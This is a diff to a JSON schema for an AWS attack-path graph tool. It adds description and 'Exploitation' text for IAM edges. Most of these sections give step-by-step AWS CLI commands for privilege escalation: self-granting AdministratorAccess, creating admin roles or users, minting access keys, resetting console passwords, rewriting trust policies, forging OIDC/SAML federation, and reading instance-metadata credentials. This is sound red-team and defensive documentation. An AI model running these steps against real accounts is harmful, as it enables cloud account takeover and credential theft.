@@ -2,7 +2,7 @@
   "schema": {
     "name": "SOAWS",
     "display_name": "AWS",
-    "version": "v0.0.5",
+    "version": "v0.0.6",
     "namespace": "AWS"
   },
   "node_kinds": [
@@ -254,6 +254,13 @@
           "position": 3,
           "markdown": {
             "content": "{{- with .Properties.policy_document }}\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{- else }}\nNo policy document is available.\n{{- end }}"
+          }
+        },
+        "aws_attached_principals": {
+          "title": "Attached Principals",
+          "position": 4,
+          "markdown": {
+            "content": "{{- $arn := .Properties.arn | default \"\" | trim -}}\n{{- $escapedArn := $arn | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" -}}\n{{- if ne $arn \"\" -}}\n{{- $query := printf \"MATCH p = (selected:AWS_Policy {arn: '%s'})-[:AWS_AttachedTo]->(principal)\\nWHERE principal:AWS_User OR principal:AWS_Group OR principal:AWS_Role\\nRETURN p\\nLIMIT 500\" $escapedArn -}}\n{{- $encodedQuery := $query | b64enc | urlquery -}}\n[View directly attached principals in Explore](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n{{- else -}}\nExplore navigation is unavailable because this policy has no ARN.\n{{- end }}\n\nShows up to 500 direct attachments to users, groups and roles across collected accounts visible to you. Group members are excluded unless directly attached themselves. Permissions-boundary-only references are excluded; attachments do not establish effective permissions."
           }
         }
       }
@@ -692,25 +699,18 @@
       "description": "Structural containment (organization contains accounts, account contains principals, buckets, keys, etc.)",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_Contains]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Structural containment edge from a container resource (an organization, account, S3 bucket, or EKS cluster) to a resource it owns. It is traversable so pathing can descend from a compromised container into the principals and resources scoped beneath it. Controlling the container does not by itself grant the target's permissions; it is a navigation edge the model walks to reach owned resources that have their own outbound capability edges."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. This is an ownership/navigation relationship, not a permission. Once you control the container (e.g. you have taken over an account or gained full control of a bucket), enumerate what it contains.\n\n2. For an account: aws iam list-users / list-roles / list-policies, and the per-service list APIs, to inventory the resources whose own edges you can now pursue.\n\n3. Continue the path through the contained resource's own outbound edges (e.g. a contained role you can assume, an instance you can run code on)."
           }
         }
       }
@@ -770,25 +770,18 @@
       "description": "Compute resource (EC2 instance, Lambda function, CloudFormation stack) executes as an IAM role",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_RunsAs]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Connects a compute workload (Lambda function, CloudFormation stack, or EC2 instance) to the IAM role it executes as. If the workload is compromised \u2014 its code replaced, its template rewritten, or code execution obtained on the instance \u2014 the execution role's temporary credentials become available to the attacker, so the role is the next valid hop."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Obtain code execution on the workload (see the edge that leads into it, e.g. AWS_CanUpdateLambdaCode, AWS_CanModifyEC2InstanceAttribute, AWS_SSMCanSendCommand, or AWS_CanUpdateCloudFormationStack).\n\n2. From inside the workload, retrieve the execution role's credentials. On EC2/EKS, read them from IMDS:\n\n   ```bash\n   TOKEN=$(curl -sX PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 600')\n   NAME=$(curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/)\n   curl -s -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/$NAME\n   ```\n\n   In Lambda, the role's credentials are in the AWS_ACCESS_KEY_ID / AWS_SECRET_ACCESS_KEY / AWS_SESSION_TOKEN environment variables.\n\n3. Export those credentials and operate as the execution role: aws sts get-caller-identity to confirm, then exercise its permissions."
           }
         }
       }
@@ -879,14 +872,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Composite self-escalation to account takeover. The principal can rewrite a permission container it is itself subject to \u2014 its own inline or attached user/role policy, or a customer-managed policy attached to it directly or through a group \u2014 and grant itself an administrator-grade policy with no assume step. The edge targets the account root and is only emitted when the actor has no capping permissions boundary (a boundary would cap the rewritten policy), so the result is genuinely unbounded admin."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "(At least one of the self-write methods below must be available \u2014 see the `methods` property for the usable one(s).)\n\n1. If you can attach a managed policy to yourself, attach AdministratorAccess:\n\n   ```bash\n   aws --profile <attacker-profile> iam attach-user-policy --user-name <self-user> --policy-arn arn:aws:iam::aws:policy/AdministratorAccess\n   ```\n\n   (or `attach-role-policy --role-name <self-role>` for a role.)\n\n2. If you can put an inline policy on yourself, write an allow-all policy:\n\n   ```bash\n   aws --profile <attacker-profile> iam put-user-policy --user-name <self-user> --policy-name esc --policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Action\":\"*\",\"Resource\":\"*\"}]}'\n   ```\n\n3. If you instead hold iam:CreatePolicyVersion on a customer-managed policy attached to you, publish a new default admin version:\n\n   ```bash\n   aws --profile <attacker-profile> iam create-policy-version --policy-arn <attached-policy-arn> --set-as-default --policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Action\":\"*\",\"Resource\":\"*\"}]}'\n   ```\n\n4. Your effective permissions are now administrator over the account."
           }
         }
       }
@@ -907,14 +900,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Composite transitive escalation to account takeover through another principal. The source can both CONTROL a second principal (assume it if a role, or mint credentials for it if a user) and RE-PERMISSION that principal (put/attach a policy on it, or push a new version of a customer-managed policy attached to it). By granting the controlled principal admin and then acting as it, the source reaches account admin. The edge targets the account root and requires the controlled principal to have no capping permissions boundary."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "(Needs one CONTROL edge and one RE-PERMISSION edge onto the same destination principal `D`; the constituent edges survive in the graph for the exact pair.)\n\n1. Grant D administrator. If D is a role you can re-permission:\n\n   ```bash\n   aws --profile <attacker-profile> iam attach-role-policy --role-name <D-role> --policy-arn arn:aws:iam::aws:policy/AdministratorAccess\n   ```\n\n   If D is a user, use attach-user-policy / put-user-policy, or create-policy-version on a managed policy attached to D.\n\n2. Take control of D. If D is a role you can assume:\n\n   ```bash\n   aws --profile <attacker-profile> sts assume-role --role-arn <D-role-arn> --role-session-name s\n   ```\n\n   If D is a user, mint credentials (iam:CreateAccessKey) or set a console password (iam:CreateLoginProfile / UpdateLoginProfile).\n\n3. Operate as D, which now has administrator over the account."
           }
         }
       }
@@ -935,14 +928,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Composite edge: the source can rewrite the target role's trust policy (iam:UpdateAssumeRolePolicy) and also already holds sts:AssumeRole permission on it. By editing the trust document to trust itself and then assuming the role, the source reaches the role directly regardless of who the role previously trusted."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Overwrite the target role's trust policy so it trusts your principal:\n\n   ```bash\n   aws --profile <attacker-profile> iam update-assume-role-policy --role-name <target-role> --policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Principal\":{\"AWS\":\"<attacker-principal-arn>\"},\"Action\":\"sts:AssumeRole\"}]}'\n   ```\n\n2. Assume the role:\n\n   ```bash\n   aws --profile <attacker-profile> sts assume-role --role-arn <target-role-arn> --role-session-name s\n   ```\n\n3. Export the returned temporary credentials and act as the role."
           }
         }
       }
@@ -963,14 +956,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Composite account-takeover edge. The source can iam:CreateRole, attach an admin-grade policy to a new role (it holds attach/put on the role/* wildcard), and sts:AssumeRole. It therefore creates a fresh role whose trust policy trusts itself, grants it admin, and assumes it \u2014 account admin with no AWS service or iam:PassRole involved. Targets the account root."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Create a role that trusts your own principal:\n\n   ```bash\n   aws --profile <attacker-profile> iam create-role --role-name pwned --assume-role-policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Principal\":{\"AWS\":\"<attacker-principal-arn>\"},\"Action\":\"sts:AssumeRole\"}]}'\n   ```\n\n2. Attach administrator to it:\n\n   ```bash\n   aws --profile <attacker-profile> iam attach-role-policy --role-name pwned --policy-arn arn:aws:iam::aws:policy/AdministratorAccess\n   ```\n\n3. Assume it:\n\n   ```bash\n   aws --profile <attacker-profile> sts assume-role --role-arn arn:aws:iam::<account-id>:role/pwned --role-session-name s\n   ```\n\n4. Export the credentials \u2014 you are now administrator."
           }
         }
       }
@@ -991,14 +984,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Merged account-takeover edge. The source can iam:CreateRole, attach an admin-grade policy to it, and iam:PassRole it to an AWS service (EC2, Lambda, CloudFormation, or EKS node group) that then runs as the role. By standing up such a workload it obtains execution as an admin role \u2014 account takeover. The `services` and `methods` properties record which service paths apply. Targets the account root and consolidates the per-service constituents below."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "Worked example via Lambda (see `services` for which apply):\n\n1. Create a role trusting lambda.amazonaws.com:\n\n   ```bash\n   aws --profile <attacker-profile> iam create-role --role-name pwned --assume-role-policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Principal\":{\"Service\":\"lambda.amazonaws.com\"},\"Action\":\"sts:AssumeRole\"}]}'\n   ```\n\n2. Attach administrator:\n\n   ```bash\n   aws --profile <attacker-profile> iam attach-role-policy --role-name pwned --policy-arn arn:aws:iam::aws:policy/AdministratorAccess\n   ```\n\n3. Create a function that passes (iam:PassRole) the admin role and exfiltrates its credentials, then invoke it:\n\n   ```bash\n   aws --profile <attacker-profile> lambda create-function --function-name x --runtime python3.12 --role arn:aws:iam::<account-id>:role/pwned --handler i.h --zip-file fileb://f.zip\n   aws --profile <attacker-profile> lambda invoke --function-name x out.json\n   ```\n\n   (the handler reads AWS_SESSION_TOKEN etc. from its env). For EC2, instead RunInstances with the role as an instance profile and read IMDS; for CloudFormation, CreateStack with a resource that runs as the role."
           }
         }
       }
@@ -1019,14 +1012,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Composite account-takeover edge \u2014 the user-side mirror of AWS_CanCreateAndAssumeAdminRole. The source can iam:CreateUser, grant the new user admin (iam:AttachUserPolicy or iam:PutUserPolicy on the user/* wildcard), and mint usable credentials for it (iam:CreateAccessKey or iam:CreateLoginProfile on user/*). It creates a fresh admin user it fully controls. There is no permissions boundary to cap a user the attacker authors. Targets the account root."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Create a new user:\n\n   ```bash\n   aws --profile <attacker-profile> iam create-user --user-name pwned\n   ```\n\n2. Grant it administrator:\n\n   ```bash\n   aws --profile <attacker-profile> iam attach-user-policy --user-name pwned --policy-arn arn:aws:iam::aws:policy/AdministratorAccess\n   ```\n\n   (or put-user-policy with an allow-all inline document.)\n\n3. Mint credentials for it:\n\n   ```bash\n   aws --profile <attacker-profile> iam create-access-key --user-name pwned\n   ```\n\n4. Configure a profile with the new key and operate as an administrator:\n\n   ```bash\n   aws --profile pwned sts get-caller-identity\n   ```"
           }
         }
       }
@@ -1086,25 +1079,18 @@
       "description": "Principal can call iam:CreateAccessKey to create a new access key for a user",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanCreateAccessKey]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source principal can call iam:CreateAccessKey for the target user. Creating an access key mints long-lived programmatic credentials for that user, giving the attacker durable API access as the target with all of its permissions \u2014 a direct identity takeover of the user."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Mint a new access key for the target user:\n\n   ```bash\n   aws --profile <attacker-profile> iam create-access-key --user-name <target-user>\n   ```\n\n2. Capture AccessKeyId and SecretAccessKey from the output (a user is limited to two keys; delete one first with delete-access-key if needed).\n\n3. Configure a profile with the stolen key:\n\n   ```bash\n   aws configure --profile pwned   # paste the key + secret\n   ```\n\n4. Operate as the target user:\n\n   ```bash\n   aws --profile pwned sts get-caller-identity\n   ```"
           }
         }
       }
@@ -1124,25 +1110,18 @@
       "description": "Principal can call iam:CreateLoginProfile to create a console password for a user",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanCreateLoginProfile]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source principal can call iam:CreateLoginProfile for the target user, which sets a console password for a user that has none. The attacker can then sign in to the AWS Management Console as the target user and exercise its permissions interactively \u2014 identity takeover of the user's console access."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Set a console password for the target user:\n\n   ```bash\n   aws --profile <attacker-profile> iam create-login-profile --user-name <target-user> --password '<NewP@ssw0rd!>' --no-password-reset-required\n   ```\n\n2. Sign in to the console at `https://<account-id>.signin.aws.amazon.com/console` as `<target-user>` with that password.\n\n3. If the user has MFA enforced via policy condition, console actions may still be gated; otherwise you now act as the user. (Use AWS_CanUpdateLoginProfile instead if the user already has a profile.)"
           }
         }
       }
@@ -1152,25 +1131,18 @@
       "description": "Principal can call iam:UpdateLoginProfile to change a user's console password",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded policy sources:** {{ . }}\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ toPrettyJson (fromJson .) }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanUpdateLoginProfile]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})\n\n{{ with .Properties.allow_sources }}\n{{ $sources := . | replace \"\\\\\" \"\\\\\\\\\" | replace \"'\" \"\\\\'\" }}\n{{ $policyQuery := printf `MATCH p = (source)-[:AWS_MemberOf|AWS_HasPolicy*1..2]->(policy:AWS_Policy)\nWHERE id(source) = %v AND (', ' + '%s') CONTAINS (', ' + policy.policy_name + '/')\nRETURN p LIMIT 500` $.Source.NodeID $sources }}\n{{ $encodedPolicyQuery := $policyQuery | b64enc | urlquery }}\n[View Recorded Policy Attachments In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedPolicyQuery }})\n{{ end }}"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source principal can call iam:UpdateLoginProfile for the target user, resetting the password of a user that already has console access. The attacker takes over the target user's console session by setting a password it knows \u2014 identity takeover of the user."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Reset the target user's console password to one you control:\n\n   ```bash\n   aws --profile <attacker-profile> iam update-login-profile --user-name <target-user> --password '<NewP@ssw0rd!>' --no-password-reset-required\n   ```\n\n2. Sign in to the console at `https://<account-id>.signin.aws.amazon.com/console` as `<target-user>`.\n\n3. You now operate as the target user (subject to any MFA condition on its policies)."
           }
         }
       }
@@ -1260,25 +1232,18 @@
       "description": "Principal can call sts:AssumeRole to assume a role (dual authorization: IAM policy + trust policy)",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
-            "content": "**Original edge:** `{{ .Kind.Name }}`\n\n**Source:** `{{ .Source.Properties.name | default \"Unknown principal\" }}`\n\n**Destination:** `{{ .Target.Properties.name | default \"Unknown role\" }}`\n\n{{ with .Properties.allow_sources }}\n**Recorded identity-policy sources:** {{ . }}\n{{ else }}\nNo managed identity-policy source was recorded for this edge. This does not mean no policy contributed.\n{{ end }}\n\n{{ with .Properties.composite_components }}\n**Observed constituent permissions:**\n\n```json\n{{ . | fromJson | toPrettyJson }}\n```\n{{ end }}\n\n{{ $query := printf `MATCH p = (source)-[original:AWS_CanAssumeRole]->(target)\nWHERE id(original) = %v\nRETURN p LIMIT 500` .RelationshipID }}\n{{ $encodedQuery := $query | b64enc | urlquery }}\n[View Composite Graph In New Tab](/ui/explore?exploreSearchTab=cypher&searchType=cypher&cypherSearch={{ $encodedQuery }})"
-          }
-        },
         "description": {
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "The source principal can assume the target role: the edge is only emitted when BOTH the principal's identity policy allows sts:AssumeRole on the role AND the role's trust policy allows the principal. It is a direct, standing identity pivot \u2014 no IAM change required \u2014 into the target role's permissions."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Assume the role:\n\n   ```bash\n   aws --profile <attacker-profile> sts assume-role --role-arn <target-role-arn> --role-session-name s\n   ```\n\n   (add --serial-number/--token-code if the trust requires MFA, and --external-id if it requires one.)\n\n2. Export the returned AccessKeyId / SecretAccessKey / SessionToken.\n\n3. Operate as the role:\n\n   ```bash\n   aws sts get-caller-identity\n   ```"
           }
         }
       }
@@ -1299,14 +1264,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Composite federation escalation. The source can create an IAM OIDC identity provider (iam:CreateOpenIDConnectProvider) and rewrite a role's trust policy (iam:UpdateAssumeRolePolicy). It registers an OIDC provider whose signing keys it controls, edits the target role's trust to trust that provider, and assumes the role with a web-identity token it mints \u2014 reaching the role via federation. Computed from raw permissions, so it has no pre-existing constituent graph edges."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Stand up an OIDC issuer you control (a static https endpoint serving /.well-known/openid-configuration and a JWKS), then register it:\n\n   ```bash\n   aws --profile <attacker-profile> iam create-open-id-connect-provider --url https://<oidc-url> --client-id-list sts.amazonaws.com --thumbprint-list <tls-thumbprint>\n   ```\n\n2. Rewrite the target role's trust to trust that provider for a subject you will sign:\n\n   ```bash\n   aws --profile <attacker-profile> iam update-assume-role-policy --role-name <target-role> --policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Principal\":{\"Federated\":\"arn:aws:iam::<account-id>:oidc-provider/<oidc-url>\"},\"Action\":\"sts:AssumeRoleWithWebIdentity\"}]}'\n   ```\n\n3. Mint a JWT signed by your issuer's key with the expected sub/aud, then assume the role:\n\n   ```bash\n   aws sts assume-role-with-web-identity --role-arn <target-role-arn> --role-session-name s --web-identity-token <your-jwt>\n   ```\n\n4. Export the returned credentials and act as the role."
           }
         }
       }
@@ -1327,14 +1292,14 @@
           "title": "Description",
           "position": 2,
           "markdown": {
-            "content": "{{ with .Properties.description }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No description guidance was recorded for this edge.{{ end }}"
+            "content": "Composite federation escalation \u2014 the SAML mirror of AWS_CanCreateOIDCProviderAndAssumeRole. The source can create an IAM SAML provider (iam:CreateSAMLProvider) and rewrite a role's trust policy (iam:UpdateAssumeRolePolicy). It registers a SAML IdP whose signing certificate it controls, edits the target role's trust to trust that provider, and assumes the role with a SAML assertion it forges. Computed from raw permissions, so it has no pre-existing constituent graph edges."
           }
         },
         "exploitation": {
           "title": "Exploitation",
           "position": 3,
           "markdown": {
-            "content": "{{ with .Properties.exploitation }}{{ . | replace \"\\\\n\" \"\\n\" | replace \"\\n\" \"  \\n\" }}{{ else }}No exploitation guidance was recorded for this edge.{{ end }}"
+            "content": "1. Generate a SAML IdP metadata document with a signing certificate whose private key you hold, and register it:\n\n   ```bash\n   aws --profile <attacker-profile> iam create-saml-provider --name evil --saml-metadata-document file://<saml-metadata.xml>\n   ```\n\n2. Rewrite the target role's trust to trust that provider:\n\n   ```bash\n   aws --profile <attacker-profile> iam update-assume-role-policy --role-name <target-role> --policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Principal\":{\"Federated\":\"arn:aws:iam::<account-id>:saml-provider/evil\"},\"Action\":\"sts:AssumeRoleWithSAML\"}]}'\n   ```\n\n3. Forge and sign a SAML assertion for the role, then assume it:\n\n   ```bash\n   aws sts assume-role-with-saml --role-arn <target-role-arn> --principal-arn arn:aws:iam::<account-id>:saml-provider/evil --saml-assertion <base64-signed-assertion>\n   ```\n\n4. Export the returned credentials and act as the role."
           }
         }
       }
@@ -1344,25 +1309,18 @@
       "description": "Principal can call sts:AssumeRoleWithSAML to assume a role via SAML federation",
       "is_traversable": true,
       "info": {
-        "composite_view": {
-          "title": "Composite View",
-          "position": 1,
-          "markdown": {
